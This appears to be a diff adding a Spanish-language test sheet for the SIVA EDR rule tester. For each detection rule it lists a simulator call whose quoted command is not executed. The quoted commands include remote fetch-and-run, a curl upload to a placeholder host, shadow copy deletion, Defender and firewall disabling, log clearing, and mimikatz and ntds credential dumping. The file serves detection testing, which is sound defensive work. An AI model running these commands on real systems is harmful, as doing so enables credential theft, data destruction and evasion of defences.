@@ -1,0 +1,253 @@
+# -*- coding: utf-8 -*-
+# ⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⣀⠤⠻⢿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⡇
+# ⠀⠀⠀⠀⠀⠀⠀⠀⠀⡠⢊⣤⣄⣀⠀⠉⠛⠿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⠀
+# ⠀⠀⠀⠀⠀⠀⠀⠀⢠⠁⣾⣿⠏⠀⠈⠲⣤⣄⣀⠈⠙⠛⠿⠿⣿⣿⣿⣿⠇⠀
+# ⠀⠀⠀⠀⠀⠀⠀⠀⠈⢸⣿⣿⠀⠀⠀⠛⠈⠻⣿⣿⣶⣦⣤⣀⡀⠀⠉⠉⢂⠀
+# ⠀⠀⠀⠀⠀⠀⠀⠀⠘⡈⠿⣿⡄⠀⠀⠀⠀⠀⢈⡟⠛⠛⠛⣛⡛⠛⠒⣦⡀⠃
+# ⠀⠀⠀⠀⠀⠀⠀⠀⠀⠈⣦⣌⡙⠲⢤⣀⣠⣴⣿⡇⠀⠀⠀⠈⠁⠀⢀⣿⡗⠸
+# ⠀⠀⠀⠀⠀⠀⠀⠀⠀⢀⣿⣿⣿⣶⣤⣉⠙⠻⠿⣿⣄⡀⠀⠀⠀⣠⣾⡿⢁⠃
+# ⠀⠀⠀⠀⠀⠀⠀⠀⠀⢸⡟⠉⠿⢿⣿⣿⣿⣷⣶⣤⣌⣉⣙⠛⠛⠛⢋⠐⠁⠀
+# ⠀⠀⠀⠀⠀⠀⢀⣀⡀⡿⠄⠘⠠⢀⠌⠉⠛⠻⠿⢿⣿⣿⣿⣿⡟⠁⠀⠀⠀⠀
+# ⠀⣀⣤⣶⣾⣿⣿⣿⢻⣷⣀⠁⠀⡀⠀⠂⠤⢀⡀⡀⠀⠘⢹⡿⠀⠀⠀⠀⠀⠀
+# ⠙⢿⣿⣿⣿⣿⣿⣿⣧⡻⣿⣷⣤⣀⠁⠐⠀⠀⠰⠀⣀⣀⣼⠁⠀⠀⠀⠀⠀⠀
+# ⠀⠀⠉⠻⣿⣿⣿⣿⣿⣿⣮⣛⢿⣿⣿⣷⣦⣤⣤⣤⣤⣾⢣⣦⡀⠀⠀⠀⠀⠀
+# ⠀⠀⠀⠀⠀⠙⠻⣿⣿⣿⣿⣿⣿⣾⣭⣽⣟⣛⣛⣛⣻⣥⣿⣿⣿⣦⠀⠀⠀⠀
+# ⠀⠀⠀⠀⠀⠀⠀⠀⠉⠛⠿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣷⡀⠀⠀
+# ⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠈⠉⠛⠛⠿⠿⠿⣿⣿⣿⣿⣿⣿⠿⠿⠓⠀⠀
+# SIVA EDR
+# Carlos Enrique Miguel Martinez 2027 - 2030
+SIVA - COMANDOS DE PRUEBA DESDE CMD
+Carlos Enrique Miguel Martinez
+
+Abra CMD dentro de la carpeta extraida de siva.zip. Si hace falta, use:
+cd /d "C:\ruta\SIVA"
+
+Los comandos siguientes llaman al simulador. El valor de --command NO se ejecuta.
+--record guarda el evento y sus alertas en la base de datos LOCAL de esa maquina.
+Compruebe que la salida incluya el identificador de la regla indicada. Un evento
+puede coincidir ademas con otras reglas. Si el dashboard central esta en otra PC,
+estas pruebas locales no se transmiten automaticamente a ese servidor.
+example.invalid y 192.0.2.10 son direcciones de ejemplo.
+
+PROC-001 - PowerShell encoded or hidden execution
+bin\SIVA-RuleTester.exe --process powershell.exe --command "powershell -EncodedCommand ZQB4AGE=" --record
+
+PROC-002 - Command-line transfer utility
+bin\SIVA-RuleTester.exe --process curl.exe --command "curl https://example.invalid/file" --record
+
+PROC-003 - Script host with remote or active content
+bin\SIVA-RuleTester.exe --process wscript.exe --command "wscript https://example.invalid/a.js" --record
+
+PROC-004 - Executable launched from a user-writable directory
+bin\SIVA-RuleTester.exe --process sample.exe --command "sample.exe" --executable "C:\Users\analyst\Downloads\sample.exe" --record
+
+PROC-005 - CMD suspicious activity
+bin\SIVA-RuleTester.exe --process cmd.exe --command "cmd /c sc create Demo binPath= demo.exe" --record
+
+PROC-006 - CMD obfuscated command
+bin\SIVA-RuleTester.exe --process cmd.exe --command "cmd /c !demo!" --record
+
+PROC-007 - Rundll32 with script or suspicious DLL
+bin\SIVA-RuleTester.exe --process rundll32.exe --command "rundll32 C:\Users\analyst\AppData\Local\Temp\demo.dll,Run" --record
+
+PROC-008 - Regsvr32 remote scriptlet execution
+bin\SIVA-RuleTester.exe --process regsvr32.exe --command "regsvr32 /s /n /u /i:https://example.invalid/a.sct scrobj.dll" --record
+
+PROC-009 - Mshta executing HTA or script
+bin\SIVA-RuleTester.exe --process mshta.exe --command "mshta https://example.invalid/a.hta" --record
+
+PROC-010 - WMIC execution or reconnaissance
+bin\SIVA-RuleTester.exe --process wmic.exe --command "wmic process call create calc.exe" --record
+
+PROC-011 - Scheduled task activity
+bin\SIVA-RuleTester.exe --process schtasks.exe --command "schtasks /create /tn Demo /tr demo.exe" --record
+
+PROC-012 - Windows service manipulation
+bin\SIVA-RuleTester.exe --process sc.exe --command "sc create Demo binPath= demo.exe" --record
+
+PROC-013 - Account, group, or share manipulation
+bin\SIVA-RuleTester.exe --process net.exe --command "net user Demo Password /add" --record
+
+PROC-014 - Backup or shadow copy deletion
+bin\SIVA-RuleTester.exe --process vssadmin.exe --command "vssadmin delete shadows /all" --record
+
+PROC-015 - Boot configuration modification
+bin\SIVA-RuleTester.exe --process bcdedit.exe --command "bcdedit /set recoveryenabled no" --record
+
+PROC-016 - Permission modification
+bin\SIVA-RuleTester.exe --process icacls.exe --command "icacls C:\Data /grant Users:F" --record
+
+PROC-017 - Security process termination
+bin\SIVA-RuleTester.exe --process taskkill.exe --command "taskkill /f /im MsMpEng.exe" --record
+
+PROC-018 - Security service manipulation
+bin\SIVA-RuleTester.exe --process sc.exe --command "sc stop WinDefend" --record
+
+PROC-019 - Registry defense evasion
+bin\SIVA-RuleTester.exe --process reg.exe --command "reg add HKLM\Software\Policy /v DisableAntiSpyware /d 1" --record
+
+PROC-020 - CMD writing to system directory
+bin\SIVA-RuleTester.exe --process cmd.exe --command "cmd /c echo data > C:\Windows\System32\demo.txt" --record
+
+PROC-021 - Nmap installation or execution
+bin\SIVA-RuleTester.exe --process nmap.exe --command "nmap -sV 192.0.2.10" --record
+bin\SIVA-RuleTester.exe --process winget.exe --command "winget install --id Insecure.Nmap" --record
+bin\SIVA-RuleTester.exe --process powershell.exe --command "choco install nmap -y" --record
+bin\SIVA-RuleTester.exe --process pythonw.exe --executable "C:\Program Files (x86)\Nmap\zenmap\bin\pythonw.exe" --command "\"C:\Program Files (x86)\Nmap\zenmap\bin\pythonw.exe\" -c \"from zenmapGUI.App import run;run()\"" --record
+
+PROC-022 - SMB discovery or enumeration
+bin\SIVA-RuleTester.exe --process powershell.exe --command "Get-SmbShare" --record
+
+PROC-024 - Advanced IP Scanner installation or execution
+bin\SIVA-RuleTester.exe --process advanced_ip_scanner.exe --command "advanced_ip_scanner.exe" --record
+bin\SIVA-RuleTester.exe --process winget.exe --command "winget install --id Famatech.AdvancedIPScanner" --record
+bin\SIVA-RuleTester.exe --process powershell.exe --command "choco install advanced-ip-scanner -y" --record
+
+PROC-025 - Ncat network utility execution
+bin\SIVA-RuleTester.exe --process ncat.exe --command "ncat.exe 192.0.2.10 443" --record
+
+PROC-026 - System and network discovery
+bin\SIVA-RuleTester.exe --process cmd.exe --command "whoami /all" --record
+
+PROC-027 - Active Directory discovery
+bin\SIVA-RuleTester.exe --process nltest.exe --command "nltest /dclist:example.test" --record
+
+PROC-028 - Credential dumping behavior
+bin\SIVA-RuleTester.exe --process mimikatz.exe --command "mimikatz sekurlsa::logonpasswords" --record
+
+PROC-029 - Remote command execution
+bin\SIVA-RuleTester.exe --process winrs.exe --command "winrs -r:host.example.test whoami" --record
+
+PROC-030 - Windows event log clearing
+bin\SIVA-RuleTester.exe --process wevtutil.exe --command "wevtutil cl Security" --record
+
+PROC-031 - Microsoft Defender configuration tampering
+bin\SIVA-RuleTester.exe --process powershell.exe --command "Set-MpPreference -DisableRealtimeMonitoring true" --record
+
+PROC-032 - Windows Firewall weakening
+bin\SIVA-RuleTester.exe --process netsh.exe --command "netsh advfirewall set allprofiles state off" --record
+
+PROC-033 - Registry or Startup persistence
+bin\SIVA-RuleTester.exe --process reg.exe --command "reg add HKCU\Software\Microsoft\Windows\CurrentVersion\Run" --record
+
+PROC-034 - Registry credential hive export
+bin\SIVA-RuleTester.exe --process reg.exe --command "reg save HKLM\SAM C:\Temp\sam.hiv" --record
+
+PROC-035 - PowerShell execution policy bypass
+bin\SIVA-RuleTester.exe --process powershell.exe --command "powershell -ExecutionPolicy Bypass" --record
+
+PROC-036 - Curl executable download
+bin\SIVA-RuleTester.exe --process curl.exe --command "curl https://example.invalid/demo.exe" --record
+
+PROC-037 - PowerShell remote expression execution
+bin\SIVA-RuleTester.exe --process powershell.exe --command "iex iwr https://example.invalid/x" --record
+
+PROC-038 - PowerShell web download to file
+bin\SIVA-RuleTester.exe --process powershell.exe --command "Invoke-WebRequest https://example.invalid/x -OutFile x" --record
+
+PROC-039 - PowerShell REST request
+bin\SIVA-RuleTester.exe --process powershell.exe --command "Invoke-RestMethod https://example.invalid/api" --record
+
+PROC-040 - BITS transfer from command line
+bin\SIVA-RuleTester.exe --process bitsadmin.exe --command "bitsadmin /transfer demo https://example.invalid/x x" --record
+
+PROC-041 - Certutil remote retrieval
+bin\SIVA-RuleTester.exe --process certutil.exe --command "certutil -urlcache -split -f https://example.invalid/x" --record
+
+PROC-042 - Remote MSI installation
+bin\SIVA-RuleTester.exe --process msiexec.exe --command "msiexec /i https://example.invalid/x.msi" --record
+
+PROC-043 - Account enumeration
+bin\SIVA-RuleTester.exe --process net.exe --command "net user" --record
+
+PROC-044 - Remote share mapping
+bin\SIVA-RuleTester.exe --process net.exe --command "net use \\host\share" --record
+
+PROC-045 - Network connection inventory
+bin\SIVA-RuleTester.exe --process netstat.exe --command "netstat -an" --record
+
+PROC-046 - PowerShell TCP connection inventory
+bin\SIVA-RuleTester.exe --process powershell.exe --command "Get-NetTCPConnection" --record
+
+PROC-047 - PowerShell dynamic code compilation
+bin\SIVA-RuleTester.exe --process powershell.exe --command "Add-Type -TypeDefinition class A{}" --record
+
+PROC-048 - In-memory assembly loading
+bin\SIVA-RuleTester.exe --process powershell.exe --command "[Reflection.Assembly]::Load(bytes)" --record
+
+PROC-049 - PowerShell shortened encoded command
+bin\SIVA-RuleTester.exe --process powershell.exe --command "powershell -e QUJDREVGR0hJSktM" --record
+
+PROC-050 - PowerShell hidden execution
+bin\SIVA-RuleTester.exe --process powershell.exe --command "powershell -WindowStyle Hidden" --record
+
+PROC-051 - PowerShell logging tampering
+bin\SIVA-RuleTester.exe --process reg.exe --command "reg add HKLM\ScriptBlockLogging /d 0" --record
+
+PROC-052 - AMSI bypass indicator
+bin\SIVA-RuleTester.exe --process powershell.exe --command "AmsiUtils amsiInitFailed" --record
+
+PROC-053 - Curl outbound file upload
+bin\SIVA-RuleTester.exe --process curl.exe --command "curl -T demo.txt https://example.invalid/upload" --record
+
+PROC-054 - PowerShell archive staging
+bin\SIVA-RuleTester.exe --process powershell.exe --command "Compress-Archive -Path C:\Data -DestinationPath x.zip" --record
+
+PROC-055 - PowerShell scheduled task creation
+bin\SIVA-RuleTester.exe --process powershell.exe --command "Register-ScheduledTask -TaskName Demo" --record
+
+PROC-077 - Windows audit policy tampering
+bin\SIVA-RuleTester.exe --process auditpol.exe --command "auditpol /set /subcategory:Process Creation /success:disable" --record
+
+PROC-078 - USN journal deletion
+bin\SIVA-RuleTester.exe --process fsutil.exe --command "fsutil usn deletejournal /d C:" --record
+
+PROC-079 - IFEO debugger persistence
+bin\SIVA-RuleTester.exe --process reg.exe --command "reg add HKLM\Software\Microsoft\Windows NT\CurrentVersion\Image File Execution Options\notepad.exe /v Debugger /d cmd.exe" --record
+
+PROC-080 - Accessibility feature debugger persistence
+bin\SIVA-RuleTester.exe --process reg.exe --command "reg add HKLM\Software\Microsoft\Windows NT\CurrentVersion\Image File Execution Options\sethc.exe /v Debugger /d cmd.exe" --record
+
+PROC-081 - Active Directory database extraction
+bin\SIVA-RuleTester.exe --process ntdsutil.exe --command "ntdsutil activate instance ntds ifm create full C:\Temp\ntds" --record
+
+PROC-082 - DCSync credential replication
+bin\SIVA-RuleTester.exe --process mimikatz.exe --command "mimikatz lsadump::dcsync /domain:example.test /user:Administrator" --record
+
+PROC-083 - Remote service creation
+bin\SIVA-RuleTester.exe --process sc.exe --command "sc \\server01 create Demo binPath= C:\Temp\demo.exe" --record
+
+PROC-084 - Remote scheduled task creation
+bin\SIVA-RuleTester.exe --process schtasks.exe --command "schtasks /create /s server01 /tn Demo /tr cmd.exe" --record
+
+PROC-085 - Rclone outbound transfer
+bin\SIVA-RuleTester.exe --process rclone.exe --command "rclone copy C:\Data remote:backup" --record
+
+PROC-086 - Hidden CMD execution from a user-writable path
+bin\SIVA-RuleTester.exe --process cmd.exe --command "cmd /c start /b C:\Users\Public\stage.ps1" --record
+
+PROC-087 - TeamViewer installation or execution
+bin\SIVA-RuleTester.exe --process TeamViewer.exe --executable "C:\Program Files (x86)\TeamViewer\TeamViewer.exe" --command "TeamViewer.exe" --record
+bin\SIVA-RuleTester.exe --process cmd.exe --command "%APPDATA%\TeamViewer\TeamViewer.exe" --record
+
+PROC-088 - RustDesk installation or execution
+bin\SIVA-RuleTester.exe --process rustdesk.exe --executable "C:\Program Files\RustDesk\rustdesk.exe" --command "rustdesk.exe" --record
+bin\SIVA-RuleTester.exe --process powershell.exe --command "$env:LOCALAPPDATA\RustDesk\rustdesk.exe" --record
+bin\SIVA-RuleTester.exe --process cmd.exe --command "%USERPROFILE%\AppData\Local\RustDesk\rustdesk.exe" --record
+
+PROC-089 - Herramienta remota desde ruta compartida o temporal
+bin\SIVA-RuleTester.exe --process AnyDesk.exe --executable "%TEMP%\AnyDesk.exe" --command "%TEMP%\AnyDesk.exe" --record
+bin\SIVA-RuleTester.exe --process TeamViewer.exe --executable "%PUBLIC%\TeamViewer\TeamViewer.exe" --command "%PUBLIC%\TeamViewer\TeamViewer.exe" --record
+bin\SIVA-RuleTester.exe --process rustdesk.exe --executable "%ALLUSERSPROFILE%\RustDesk\rustdesk.exe" --command "%ALLUSERSPROFILE%\RustDesk\rustdesk.exe" --record
+bin\SIVA-RuleTester.exe --process rustdesk.exe --executable "\\fileserver\usuario\Tools\rustdesk.exe" --command "%HOMESHARE%\Tools\rustdesk.exe" --record
+
+NET-001 - Connection to a frequently abused remote port
+El probador EXE actual solo genera process_start. Esta comprobacion de la logica
+de network_connect requiere Python y NO registra el evento:
+python -c "from edr.detections import detect; print(detect({'event_type':'network_connect','process_name':'sample.exe','remote_address':'192.0.2.10:4444'}))"
+
+NET-002 - Script or utility using a remote administration port
+python -c "from edr.detections import detect; print(detect({'event_type':'network_connect','process_name':'powershell.exe','remote_address':'192.0.2.10:5985'}))"
+
+Nota: para comprobar captura real del agente, sincronizacion con el servidor y
+distribucion de reglas se requiere una prueba adicional de extremo a extremo.
